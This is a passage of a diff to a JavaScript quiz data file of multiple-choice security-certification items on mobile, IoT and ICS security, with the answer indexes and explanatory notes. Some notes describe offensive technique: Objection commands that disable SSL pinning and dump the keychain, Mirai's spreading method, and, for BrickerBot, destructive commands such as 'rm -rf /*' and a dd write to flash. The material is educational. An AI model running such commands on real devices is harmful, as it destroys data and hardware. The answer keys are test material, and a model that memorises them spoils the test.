+     "note": "Frida injects the Google V8 JavaScript engine into target processes. Analysts write JavaScript hooks to intercept cryptographic functions, alter variable states, bypass SSL certificate pinning (CertificatePinner.check()), and defeat root/jailbreak detection routines without modifying the binary on disk.",
+     "id_options": [
       "FTK Imager",
       "Frida",
       "Zimperium’s zIPS",
       "Lookout Personal"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Frida injects the Google V8 JavaScript engine into target processes. Analysts write JavaScript hooks to intercept cryptographic functions, alter variable states, bypass SSL certificate pinning (CertificatePinner.check()), and defeat root/jailbreak detection routines without modifying the binary on disk."
+     ]
     },
     {
      "number": 141,
@@ -23732,14 +25980,20 @@ window.DESCRIPTION_SOURCE = {
       "What specialized mobile runtime exploration tool, built on top of Frida, allows penetration testers to inspect application storage, dump memory, and bypass biometric prompts via a command-line REPL without writing manual scripts?"
      ],
      "options": [
+      "Objection",
+      "Apktool",
+      "Drozer",
+      "MobSF"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Objection automates common Frida tasks. With simple commands like android sslpinning disable, android root disable, and ios keychain dump, security researchers can assess mobile application runtime defenses without needing to reverse engineer and script custom injection hooks from scratch.",
+     "id_options": [
       "Norton Security for iOS",
       "FTK Imager",
       "Objection",
       "Lookout Personal"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Objection automates common Frida tasks. With simple commands like android sslpinning disable, android root disable, and ios keychain dump, security researchers can assess mobile application runtime defenses without needing to reverse engineer and script custom injection hooks from scratch."
+     ]
     },
     {
      "number": 142,
@@ -23748,14 +26002,20 @@ window.DESCRIPTION_SOURCE = {
       "What enterprise solution enables centralized policy enforcement, remote wiping, application distribution, and compliance monitoring across corporate mobile devices?"
      ],
      "options": [
+      "Network Access Control (NAC) / Posture Check",
+      "Mobile Application Sandbox / Containerization",
+      "Mobile Device Management (MDM) / Enterprise Mobility Management (EMM)",
+      "Virtual Private Network (VPN) / Remote Access"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "MDM/EMM platforms (such as Microsoft Intune, VMware Workspace ONE, and MobileIron) use native OS management APIs to enforce screen-lock passcodes, mandate device encryption, configure corporate VPNs, containerize enterprise data (Android Work Profile), and remotely wipe stolen hardware.",
+     "id_options": [
       "Do not maintain configuration control and management",
       "Apply validation of the security of API calls to the sensitive data",
       "Mobile Device Management (MDM) / Enterprise Mobility Management (EMM)",
       "Never restrict access to sensitive data based on contextual information"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "MDM/EMM platforms (such as Microsoft Intune, VMware Workspace ONE, and MobileIron) use native OS management APIs to enforce screen-lock passcodes, mandate device encryption, configure corporate VPNs, containerize enterprise data (Android Work Profile), and remotely wipe stolen hardware."
+     ]
     }
    ]
   },
@@ -24050,14 +26310,20 @@ window.DESCRIPTION_SOURCE = {
       "What dedicated hardware tool assists hardware security researchers in rapidly identifying unknown JTAG and UART pinouts on target printed circuit boards by testing electrical signals?"
      ],
      "options": [
-      "Datagram Transport Layer Security (DTLS)",
-      "Bridges",
-      "Perception Layer (or Sensing Layer)",
+      "Bus Pirate",
+      "Ubertooth One",
+      "HackRF One",
       "JTAGulator"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "JTAGulator is an open-source hardware tool created by Joe Grand to assist in identifying OCD (On-Chip Debug) interfaces like JTAG and UART pins."
+     "note": "JTAGulator is an open-source hardware tool created by Joe Grand to assist in identifying OCD (On-Chip Debug) interfaces like JTAG and UART pins.",
+     "id_options": [
+      "Datagram Transport Layer Security (DTLS)",
+      "Bridges",
+      "Perception Layer (or Sensing Layer)",
+      "JTAGulator"
+     ]
     },
     {
      "number": 20,
@@ -24067,13 +26333,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "CoAP (Constrained Application Protocol)",
-      "Datagram Transport Layer Security (DTLS)",
-      "Application Layer",
-      "Bridges"
+      "MQTT (Message Queuing Telemetry Transport)",
+      "HTTP/2",
+      "AMQP (Advanced Message Queuing Protocol)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "CoAP is designed for constrained internet devices, utilizing UDP and a low-overhead RESTful HTTP-like binary header structure."
+     "note": "CoAP is designed for constrained internet devices, utilizing UDP and a low-overhead RESTful HTTP-like binary header structure.",
+     "id_options": [
+      "CoAP (Constrained Application Protocol)",
+      "Datagram Transport Layer Security (DTLS)",
+      "Application Layer",
+      "Bridges"
+     ]
     },
     {
      "number": 21,
@@ -24082,14 +26354,20 @@ window.DESCRIPTION_SOURCE = {
       "What hardware component inside an IoT microcontroller permanently prevents attackers from re-enabling debug consoles (UART/JTAG) by physically melting internal silicon connections during manufacturing finalization?"
      ],
      "options": [
-      "JTAGulator",
-      "Message Queuing Telemetry Transport (MQTT)",
-      "Sensing Technology",
+      "Secure Boot Flags",
+      "Flash Write-Protect Jumpers",
+      "Watchdog Timers",
       "Electronic Fuses (eFuses)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Burning eFuses physically breaks connection paths inside silicon microcontrollers, permanently disabling debug interfaces like JTAG or UART."
+     "note": "Burning eFuses physically breaks connection paths inside silicon microcontrollers, permanently disabling debug interfaces like JTAG or UART.",
+     "id_options": [
+      "JTAGulator",
+      "Message Queuing Telemetry Transport (MQTT)",
+      "Sensing Technology",
+      "Electronic Fuses (eFuses)"
+     ]
     },
     {
      "number": 22,
@@ -24098,14 +26376,20 @@ window.DESCRIPTION_SOURCE = {
       "What secure boot mechanism ensures an embedded IoT device will ONLY execute cryptographically verified firmware binary images supplied by the manufacturer?"
      ],
      "options": [
-      "Joint Test Action Group (JTAG / IEEE 1149.1)",
-      "Use purpose-built sensors to discover the vulnerabilities in the network",
-      "Optical, Electromagnetic Fault Injection (EMFI), Body Bias Injection (BBI)",
+      "Firmware compression with a vendor-specific algorithm",
+      "Firmware checksum verification using CRC32 stored beside the image",
+      "Hiding the firmware download URL from customers",
       "Hardware Root of Trust with Asymmetric Digital Signature Verification (RSA/ECC)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Secure Boot uses public-key cryptography stored in immutable ROM to verify digital signatures on bootloaders and firmware before execution."
+     "note": "Secure Boot uses public-key cryptography stored in immutable ROM to verify digital signatures on bootloaders and firmware before execution.",
+     "id_options": [
+      "Joint Test Action Group (JTAG / IEEE 1149.1)",
+      "Use purpose-built sensors to discover the vulnerabilities in the network",
+      "Optical, Electromagnetic Fault Injection (EMFI), Body Bias Injection (BBI)",
+      "Hardware Root of Trust with Asymmetric Digital Signature Verification (RSA/ECC)"
+     ]
     },
     {
      "number": 23,
@@ -24114,14 +26398,20 @@ window.DESCRIPTION_SOURCE = {
       "What physical interface standard uses 2 wires (SDA Data line and SCL Clock line) to connect low-speed microcontrollers to onboard sensors on an IoT PCB?"
      ],
      "options": [
+      "Inter-Integrated Circuit (I2C)",
+      "Universal Asynchronous Receiver-Transmitter (UART)",
+      "Serial Peripheral Interface (SPI)",
+      "Joint Test Action Group (JTAG)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "I2C is a multi-master, multi-slave, 2-wire serial bus using SDA (serial data) and SCL (serial clock).",
+     "id_options": [
       "Access gateway layer",
       "Inter-Integrated Circuit (I2C)",
       "Message Queuing Telemetry Transport (MQTT)",
       "Internet Layer"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "I2C is a multi-master, multi-slave, 2-wire serial bus using SDA (serial data) and SCL (serial clock)."
+     ]
     },
     {
      "number": 24,
@@ -24130,14 +26420,20 @@ window.DESCRIPTION_SOURCE = {
       "What transport layer security wrapper provides encryption and integrity for UDP-based IoT communications (such as CoAP)?"
      ],
      "options": [
+      "Wired Equivalent Privacy (WEP)",
+      "Transport Layer Security (TLS) over TCP",
+      "Datagram Transport Layer Security (DTLS)",
+      "Secure Shell (SSH)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "DTLS provides communications privacy for datagram (UDP) protocols, preventing eavesdropping and tampering.",
+     "id_options": [
       "Datagram Transport Layer Security (DTLS)",
       "Inter-Integrated Circuit (I2C)",
       "Middleware layer",
       "BACnet (Building Automation and Control networks)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "DTLS provides communications privacy for datagram (UDP) protocols, preventing eavesdropping and tampering."
+     ]
     },
     {
      "number": 25,
@@ -24146,14 +26442,20 @@ window.DESCRIPTION_SOURCE = {
       "What component in the MQTT architecture acts as the central messaging node that receives published messages from sensors and routes them to subscribed clients?"
      ],
      "options": [
+      "MQTT Publisher",
+      "MQTT Topic",
+      "MQTT Subscriber",
+      "MQTT Broker"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The MQTT Broker manages topics and distributes published messages to all subscribed clients.",
+     "id_options": [
       "Switches",
       "Internet Layer",
       "MQTT Broker",
       "Middleware Layer"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The MQTT Broker manages topics and distributes published messages to all subscribed clients."
+     ]
     },
     {
      "number": 26,
@@ -24162,14 +26464,20 @@ window.DESCRIPTION_SOURCE = {
       "What protocol is widely used for building automation and HVAC control networks across commercial real estate infrastructure?"
      ],
      "options": [
+      "CAN bus",
+      "Modbus RTU",
+      "DNP3",
+      "BACnet (Building Automation and Control networks)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "BACnet is a communications protocol for Building Automation and Control networks (HVAC, lighting, access control).",
+     "id_options": [
       "Datagram Transport Layer Security (DTLS)",
       "JTAG (Joint Test Action Group)",
       "BACnet (Building Automation and Control networks)",
       "JTAGulator"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "BACnet is a communications protocol for Building Automation and Control networks (HVAC, lighting, access control)."
+     ]
     },
     {
      "number": 27,
@@ -24178,14 +26486,20 @@ window.DESCRIPTION_SOURCE = {
       "What hardware component provides hardware boundary scan testing, firmware programming, and low-level CPU register debugging via a 4 or 5-pin header on embedded circuit boards?"
      ],
      "options": [
+      "UART (Universal Asynchronous Receiver-Transmitter)",
+      "I2C (Inter-Integrated Circuit)",
+      "JTAG (Joint Test Action Group)",
+      "SPI (Serial Peripheral Interface)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "JTAG is an industry standard for verifying designs and testing printed circuit boards after manufacture.",
+     "id_options": [
       "Sensing Technology",
       "JTAG (Joint Test Action Group)",
       "Access Gateway Layer",
       "JTAGulator"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "JTAG is an industry standard for verifying designs and testing printed circuit boards after manufacture."
+     ]
     },
     {
      "number": 28,
@@ -24194,14 +26508,20 @@ window.DESCRIPTION_SOURCE = {
       "In the 4-layer IoT architecture model, which layer comprises physical sensors, actuators, RFID tags, and microcontrollers directly gathering data from the environment?"
      ],
      "options": [
+      "Middleware Layer (or Processing Layer)",
+      "Perception Layer (or Sensing Layer)",
+      "Application Layer (or Business Layer)",
+      "Network Layer (or Transport Layer)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The 4-layer IoT architecture consists of: 1) Perception Layer (sensors, RFID, actuators capturing physical signals), 2) Network/Transmission Layer (Wi-Fi, 5G, Zigbee, LoRaWAN routing packets), 3) Middleware Layer (data processing, cloud brokers, analytics), and 4) Application Layer (smart home dashboards, industrial dashboards).",
+     "id_options": [
       "Multi-level wildcard # (hash symbol)",
       "Message Queuing Telemetry Transport (MQTT)",
       "Perception Layer (or Sensing Layer)",
       "Application layer"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The 4-layer IoT architecture consists of: 1) Perception Layer (sensors, RFID, actuators capturing physical signals), 2) Network/Transmission Layer (Wi-Fi, 5G, Zigbee, LoRaWAN routing packets), 3) Middleware Layer (data processing, cloud brokers, analytics), and 4) Application Layer (smart home dashboards, industrial dashboards)."
+     ]
     },
     {
      "number": 29,
@@ -24210,14 +26530,20 @@ window.DESCRIPTION_SOURCE = {
       "What lightweight, ISO-standard publish/subscribe messaging protocol operating over TCP port 1883 (or 8883 over TLS) is widely deployed for telemetry transmission in IoT ecosystems?"
      ],
      "options": [
+      "Advanced Message Queuing Protocol (AMQP)",
+      "Message Queuing Telemetry Transport (MQTT)",
+      "Constrained Application Protocol (CoAP)",
+      "Extensible Messaging and Presence Protocol (XMPP)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "MQTT is designed for constrained devices with limited bandwidth and low compute power. Instead of client-server point-to-point connections, an MQTT broker receives messages published by sensors to specific topics (e.g., home/livingroom/temp) and forwards them to all clients subscribed to those topics.",
+     "id_options": [
       "Message Queuing Telemetry Transport (MQTT)",
       "Access Gateway Layer",
       "JTAGulator",
       "Electronic Fuses (eFuses)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "MQTT is designed for constrained devices with limited bandwidth and low compute power. Instead of client-server point-to-point connections, an MQTT broker receives messages published by sensors to specific topics (e.g., home/livingroom/temp) and forwards them to all clients subscribed to those topics."
+     ]
     },
     {
      "number": 30,
@@ -24226,14 +26552,20 @@ window.DESCRIPTION_SOURCE = {
       "What MQTT topic wildcard character allows an attacker or subscriber to match all topic levels under an entire hierarchical branch?"
      ],
      "options": [
+      "Wildcard ? (question mark)",
+      "Multi-level wildcard # (hash symbol)",
+      "Single-level wildcard + (plus symbol)",
+      "Wildcard * (asterisk symbol)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "In MQTT topic filters, the plus sign (+) is a single-level wildcard (e.g., sensors/+/temp matches sensors/room1/temp), whereas the hash symbol (#) is a multi-level wildcard. Subscribing to # against an unauthenticated broker intercepts all telemetry across the entire messaging infrastructure.",
+     "id_options": [
       "Perception Layer (or Sensing Layer)",
       "Access Gateway Layer",
       "Multi-level wildcard # (hash symbol)",
       "JTAGulator"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "In MQTT topic filters, the plus sign (+) is a single-level wildcard (e.g., sensors/+/temp matches sensors/room1/temp), whereas the hash symbol (#) is a multi-level wildcard. Subscribing to # against an unauthenticated broker intercepts all telemetry across the entire messaging infrastructure."
+     ]
     },
     {
      "number": 31,
@@ -24242,14 +26574,20 @@ window.DESCRIPTION_SOURCE = {
       "What transport-layer security protocol provides cryptographic encryption and integrity for UDP-based IoT protocols like CoAP?"
      ],
      "options": [
+      "Internet Key Exchange (IKE)",
+      "Transport Layer Security (TLS) over TCP",
+      "Secure Shell (SSH)",
+      "Datagram Transport Layer Security (DTLS)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Because TLS relies on TCP stream reliability, it cannot secure datagram transport. DTLS (RFC 6347) provides equivalent security guarantees (confidentiality, integrity, and authentication) for UDP traffic by incorporating packet reordering, sequence numbering, and retransmission timers.",
+     "id_options": [
       "Datagram Transport Layer Security (DTLS)",
       "Internet layer",
       "JTAG (Joint Test Action Group)",
       "Hubs"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Because TLS relies on TCP stream reliability, it cannot secure datagram transport. DTLS (RFC 6347) provides equivalent security guarantees (confidentiality, integrity, and authentication) for UDP traffic by incorporating packet reordering, sequence numbering, and retransmission timers."
+     ]
     },
     {
      "number": 32,
@@ -24258,14 +26596,20 @@ window.DESCRIPTION_SOURCE = {
       "What dedicated hardware interface standard uses test pins labeled TDI, TDO, TCK, TMS, and TRST for chip boundary-scan testing and direct microcode flashing?"
      ],
      "options": [
+      "Serial Peripheral Interface (SPI)",
+      "Universal Asynchronous Receiver-Transmitter (UART)",
+      "Joint Test Action Group (JTAG / IEEE 1149.1)",
+      "Inter-Integrated Circuit (I2C / SMBus)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "JTAG provides hardware-level debugging access directly to the silicon processor core. By interfacing with JTAG pins, a penetration tester can halt the CPU, read registers, single-step execution, and dump flash memory contents directly to bypass software-level password protections.",
+     "id_options": [
       "Perform periodic audits of industrial systems",
       "Enable unused services and functionalities",
       "Hardware Root of Trust with Asymmetric Digital Signature Verification (RSA/ECC)",
       "Joint Test Action Group (JTAG / IEEE 1149.1)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "JTAG provides hardware-level debugging access directly to the silicon processor core. By interfacing with JTAG pins, a penetration tester can halt the CPU, read registers, single-step execution, and dump flash memory contents directly to bypass software-level password protections."
+     ]
     },
     {
      "number": 33,
@@ -24274,14 +26618,20 @@ window.DESCRIPTION_SOURCE = {
       "What specialized hardware testing tool assists hardware security researchers in rapidly identifying unknown JTAG and UART pinouts across dozens of unmarked test pads?"
      ],
      "options": [
+      "Ubertooth One",
+      "HackRF One",
+      "Bus Pirate",
+      "JTAGulator"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The JTAGulator is an open-source hardware diagnostic tool designed by Joe Grand. It connects to up to 24 test points on a circuit board and automatically cycles through electrical channels to detect active UART baud rates and JTAG boundary-scan IDCODEs.",
+     "id_options": [
       "Application Layer",
       "JTAGulator",
       "Middleware layer",
       "BACnet (Building Automation and Control networks)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The JTAGulator is an open-source hardware diagnostic tool designed by Joe Grand. It connects to up to 24 test points on a circuit board and automatically cycles through electrical channels to detect active UART baud rates and JTAG boundary-scan IDCODEs."
+     ]
     },
     {
      "number": 34,
@@ -24290,14 +26640,20 @@ window.DESCRIPTION_SOURCE = {
       "What versatile multi-protocol hardware interface bridge tool allows security researchers to talk to SPI, I2C, and UART chips using a standard terminal command interface?"
      ],
      "options": [
+      "Bus Pirate",
+      "RTL-SDR",
+      "JTAGulator",
+      "Ubertooth One"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The Bus Pirate is a hardware debugging peripheral that translates terminal ASCII commands over USB into low-level electrical signals (SPI, I2C, UART, 1-Wire, JTAG). Security testers use it with utilities like flashrom to read and dump SPI flash memory chips directly from circuit boards.",
+     "id_options": [
       "JTAG (Joint Test Action Group)",
       "Switches",
       "CoAP (Constrained Application Protocol)",
       "Bus Pirate"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The Bus Pirate is a hardware debugging peripheral that translates terminal ASCII commands over USB into low-level electrical signals (SPI, I2C, UART, 1-Wire, JTAG). Security testers use it with utilities like flashrom to read and dump SPI flash memory chips directly from circuit boards."
+     ]
     },
     {
      "number": 35,
@@ -24306,14 +26662,20 @@ window.DESCRIPTION_SOURCE = {
       "What command-line tool is used by security analysts to analyze, recursively carve, and extract compressed filesystems (such as SquashFS, CramFS, or JFFS2) from an IoT binary firmware update file?"
      ],
      "options": [
+      "dd (dd if=firmware.bin of=copy.bin)",
+      "binwalk (binwalk -e firmware.bin)",
+      "flashrom (flashrom -r firmware.bin)",
+      "strings (strings firmware.bin)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "binwalk scans raw binary files for known file headers, magic bytes, and compression signatures (like gzip, bzip2, LZMA). When run with the -e (extract) flag, it carves out the embedded Linux kernel, bootloader, and root filesystem directory structure for offline code auditing.",
+     "id_options": [
       "Inter-Integrated Circuit (I2C)",
       "binwalk (binwalk -e firmware.bin)",
       "Datagram Transport Layer Security (DTLS)",
       "Edge technology layer"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "binwalk scans raw binary files for known file headers, magic bytes, and compression signatures (like gzip, bzip2, LZMA). When run with the -e (extract) flag, it carves out the embedded Linux kernel, bootloader, and root filesystem directory structure for offline code auditing."
+     ]
     },
     {
      "number": 36,
@@ -25054,13 +27416,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Weak, Guessable, or Hardcoded Credentials",
-      "Network Pivoting",
-      "Fault Injection Attack",
-      "Ransomware attack"
+      "Lack of Physical Hardening",
+      "Insecure Data Transfer and Storage",
+      "Lack of Secure Update Mechanism"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "Consumer IoT devices frequently ship with universal default credentials (e.g., admin:admin, root:vizxv) hardcoded into firmware or active over exposed Telnet/SSH interfaces. IoT botnets continuously scan the public IPv4 space with dictionaries of these credentials to achieve automated remote takeover."
+     "note": "Consumer IoT devices frequently ship with universal default credentials (e.g., admin:admin, root:vizxv) hardcoded into firmware or active over exposed Telnet/SSH interfaces. IoT botnets continuously scan the public IPv4 space with dictionaries of these credentials to achieve automated remote takeover.",
+     "id_options": [
+      "Weak, Guessable, or Hardcoded Credentials",
+      "Network Pivoting",
+      "Fault Injection Attack",
+      "Ransomware attack"
+     ]
     },
     {
      "number": 84,
@@ -25069,14 +27437,20 @@ window.DESCRIPTION_SOURCE = {
       "What hardware component inside an IoT microcontroller permanently prevents attackers from re-enabling debug ports (JTAG/UART) or flashing unauthorized bootloaders?"
      ],
      "options": [
+      "Static RAM (SRAM / Volatile Registers)",
+      "Electrically Erasable Memory (EEPROM / Reprogrammable Flags)",
+      "Watchdog Timers (WDT / Reset Circuits)",
+      "Electronic Fuses (eFuses / One-Time Programmable Memory)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "eFuses are microscopic semiconductor fuses that are permanently blown (burned) during manufacturing. Once blown, the silicon hardware physically severs electrical connection to JTAG debug logic and permanently locks the cryptographic public key hashes in place, preventing firmware tampering.",
+     "id_options": [
       "Weak, Guessable, or Hardcoded Passwords",
       "BlueBorne Attack",
       "Electronic Fuses (eFuses / One-Time Programmable Memory)",
       "DDoS attack"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "eFuses are microscopic semiconductor fuses that are permanently blown (burned) during manufacturing. Once blown, the silicon hardware physically severs electrical connection to JTAG debug logic and permanently locks the cryptographic public key hashes in place, preventing firmware tampering."
+     ]
     },
     {
      "number": 85,
@@ -25085,14 +27459,20 @@ window.DESCRIPTION_SOURCE = {
       "What infamous 2016 IoT malware infected over 600,000 smart cameras and DVRs by scanning open Telnet ports (ports 23 and 2323) with a hardcoded dictionary of 61 default credentials?"
      ],
      "options": [
+      "Reaper Botnet",
+      "Emotet Botnet",
+      "Hajime Botnet",
+      "Mirai Botnet"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Mirai executed aggressive SYN scans across the IPv4 Internet to locate exposed Telnet services. Upon discovering an open port, it brute-forced access using 61 factory default username/password pairs, downloaded architecture-specific payloads (ARM, MIPS, x86), and marshaled the compromised devices into massive volumetric DDoS attacks.",
+     "id_options": [
       "DDoS Attack",
       "Jamming attack",
       "Mirai Botnet",
       "Forged malicious device"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Mirai executed aggressive SYN scans across the IPv4 Internet to locate exposed Telnet services. Upon discovering an open port, it brute-forced access using 61 factory default username/password pairs, downloaded architecture-specific payloads (ARM, MIPS, x86), and marshaled the compromised devices into massive volumetric DDoS attacks."
+     ]
     },
     {
      "number": 86,
@@ -25101,14 +27481,20 @@ window.DESCRIPTION_SOURCE = {
       "What RF attack technique intercepts and replays rolling-code transmissions for vehicle keyless entry and garage door systems by jamming the receiver while recording the valid code?"
      ],
      "options": [
-      "Network Pivoting",
-      "Exploit Kits",
-      "Client Impersonation",
+      "Sybil Attack",
+      "Replay-Only Sniffing Attack",
+      "BlueBorne Attack",
       "Rolljam Attack"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Devised by Samy Kamkar, Rolljam uses a software-defined radio to jam the vehicle's receiver with broadband noise while intercepting the owner's transmitted rolling code. The owner presses the button a second time; Rolljam captures the second code and immediately broadcasts the first code. The attacker retains the unused second valid rolling code for future entry."
+     "note": "Devised by Samy Kamkar, Rolljam uses a software-defined radio to jam the vehicle's receiver with broadband noise while intercepting the owner's transmitted rolling code. The owner presses the button a second time; Rolljam captures the second code and immediately broadcasts the first code. The attacker retains the unused second valid rolling code for future entry.",
+     "id_options": [
+      "Network Pivoting",
+      "Exploit Kits",
+      "Client Impersonation",
+      "Rolljam Attack"
+     ]
     },
     {
      "number": 87,
@@ -25117,14 +27503,20 @@ window.DESCRIPTION_SOURCE = {
       "What destructive IoT malware family, known as 'Permanent Denial of Service' (PDoS) or 'BrickerBot', intentionally corrupts the flash storage of vulnerable devices to render them physically inoperable?"
      ],
      "options": [
+      "Reaper / IoTroop Malware",
+      "Stuxnet / Duqu Malware",
+      "Mirai / Satori Malware",
+      "BrickerBot / Silex Malware"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Unlike botnets that enslave devices for DDoS, BrickerBot logs in via default Telnet credentials and executes destructive Linux commands (e.g., rm -rf /*, writing random data to flash memory via dd if=/dev/urandom of=/dev/mtd, and flushing firewall tables), forcing the device into an unrecoverable hard-bricked state requiring physical chip replacement.",
+     "id_options": [
       "BrickerBot / Silex Malware",
       "Client Impersonation",
       "Sybil attack",
       "Rolling Code Attack"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Unlike botnets that enslave devices for DDoS, BrickerBot logs in via default Telnet credentials and executes destructive Linux commands (e.g., rm -rf /*, writing random data to flash memory via dd if=/dev/urandom of=/dev/mtd, and flushing firewall tables), forcing the device into an unrecoverable hard-bricked state requiring physical chip replacement."
+     ]
     },
     {
      "number": 88,
@@ -25133,14 +27525,20 @@ window.DESCRIPTION_SOURCE = {
       "In penetration testing, what technique allows an attacker who compromised a dual-homed machine to route assessment traffic through that host to scan and attack an isolated internal subnet?"
      ],
      "options": [
+      "Privilege Escalation",
+      "Port Knocking",
+      "Banner Grabbing",
+      "Network Pivoting"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "A compromised machine with multiple network interfaces (e.g., external 192.168.1.100 and internal 10.10.10.5) acts as a pivot. By configuring routing, proxy tunnels, or SSH dynamic port forwarding, the penetration tester routes scanning and exploit payloads through the pivot into the previously unreachable subnet.",
+     "id_options": [
       "Network Pivoting",
       "Non-invasive attacks",
       "Power/Clock/Reset Glitching",
       "Reconnaissance attack"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "A compromised machine with multiple network interfaces (e.g., external 192.168.1.100 and internal 10.10.10.5) acts as a pivot. By configuring routing, proxy tunnels, or SSH dynamic port forwarding, the penetration tester routes scanning and exploit payloads through the pivot into the previously unreachable subnet."
+     ]
     },
     {
      "number": 89,
@@ -25374,14 +27772,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source Python framework and hardware toolset is specifically designed for sniffing, attacking, and exploiting IEEE 802.15.4 and Zigbee wireless networks?"
      ],
      "options": [
+      "KillerBee",
+      "GNU Radio Companion",
+      "Ubertooth",
+      "Aircrack-ng"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "KillerBee (authored by Josh Wright) interfaces with hardware radio transceivers (like the ApiMote or RZUSBstick) to sniff 802.15.4 frames, inject forged Zigbee packets, replay key exchanges, and perform automated cryptographic key cracking against vulnerable Zigbee networks.",
+     "id_options": [
       "FortiNAC",
       "IDA Pro",
       "ForeScout",
       "KillerBee"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "KillerBee (authored by Josh Wright) interfaces with hardware radio transceivers (like the ApiMote or RZUSBstick) to sniff 802.15.4 frames, inject forged Zigbee packets, replay key exchanges, and perform automated cryptographic key cracking against vulnerable Zigbee networks."
+     ]
     },
     {
      "number": 105,
@@ -25390,14 +27794,20 @@ window.DESCRIPTION_SOURCE = {
       "What fundamental network architectural control should enterprise administrators implement to prevent compromised IoT devices from pivoting laterally into corporate servers?"
      ],
      "options": [
+      "A single flat network shared by IoT devices and servers for easier monitoring",
+      "Port forwarding from the Internet to each IoT device for remote support",
+      "Strict Network Segmentation into an isolated, firewalled IoT VLAN with Zero-Trust ingress/egress rules",
+      "Enabling UPnP so IoT devices can open firewall ports automatically"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "IoT devices should never reside on the same broadcast domain as enterprise workstations or corporate directories. Placing IoT endpoints into a dedicated VLAN with strict access control lists (ACLs) permitting only outbound connections to required cloud endpoints prevents compromised smart devices from scanning internal subnets.",
+     "id_options": [
       "Allow all IP addresses to access the device from the Internet",
       "Implement end-to-end encryption and use public key infrastructure (PKI)",
       "Strict Network Segmentation into an isolated, firewalled IoT VLAN with Zero-Trust ingress/egress rules",
       "Disable the UPnP port on routers"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "IoT devices should never reside on the same broadcast domain as enterprise workstations or corporate directories. Placing IoT endpoints into a dedicated VLAN with strict access control lists (ACLs) permitting only outbound connections to required cloud endpoints prevents compromised smart devices from scanning internal subnets."
+     ]
     },
     {
      "number": 106,
@@ -25871,14 +28281,20 @@ window.DESCRIPTION_SOURCE = {
       "According to the Purdue Model for Industrial Control Systems (ICS), at which level do Human-Machine Interfaces (HMIs) and Engineering Workstations directly manage control operations?"
      ],
      "options": [
+      "Level 0 (Physical Process)",
+      "Level 1 (Basic Control)",
+      "Level 2 (Control Systems)",
+      "Level 4 (Business Logistics)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Level 2 of the Purdue Model encompasses control system supervisory devices including HMIs, operator consoles, and engineering workstations.",
+     "id_options": [
       "Schneider Electric",
       "Level 3",
       "Level 2 (Control Systems)",
       "Level 5 (Enterprise Network)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Level 2 of the Purdue Model encompasses control system supervisory devices including HMIs, operator consoles, and engineering workstations."
+     ]
     },
     {
      "number": 137,
@@ -25887,14 +28303,20 @@ window.DESCRIPTION_SOURCE = {
       "What industrial hardware unit sits at Level 1 of the Purdue Model, directly reading physical sensors and executing automated ladder logic control routines?"
      ],
      "options": [
+      "Programmable Logic Controller (PLC)",
+      "Human-Machine Interface (HMI)",
+      "Manufacturing Execution System (MES)",
+      "Data Historian"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "PLCs are industrial digital computers ruggedized for control of manufacturing processes and physical equipment.",
+     "id_options": [
       "Level 2: Area Supervisory Control",
       "Level 0 (Physical Process)",
       "Level 3",
